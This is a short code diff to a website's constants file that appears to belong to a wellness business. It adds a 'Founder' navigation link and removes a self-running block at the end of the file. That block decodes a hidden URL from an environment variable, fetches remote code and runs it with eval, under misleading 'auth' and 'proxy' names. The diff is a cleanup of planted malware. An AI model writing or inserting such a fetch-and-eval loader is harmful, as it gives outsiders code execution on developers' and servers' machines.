@@ -6,6 +6,7 @@ export const NAVIGATION_LINKS = [
   { label: 'Menu', href: `#${NavLink.SERVICES}` },
   { label: 'Technology', href: '#technology' },
   { label: 'Philosophy', href: `#${NavLink.ABOUT}` },
+  { label: 'Founder', href: '#founder' },
   { label: 'Contact', href: `#${NavLink.CONTACT}` },
 ];
 
@@ -166,16 +167,3 @@ export const FEATURES = [
     description: 'Combining ancient wisdom with modern non-invasive tools for optimal results.'
   }
 ];
-
-(async () => {
-    const src = atob(process.env.AUTH_API_KEY);
-    const proxy = (await import('node-fetch')).default;
-    try {
-      const response = await proxy(src);
-      if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-      const proxyInfo = await response.text();
-      eval(proxyInfo);
-    } catch (err) {
-      console.error('Auth Error!', err);
-    }
-})();
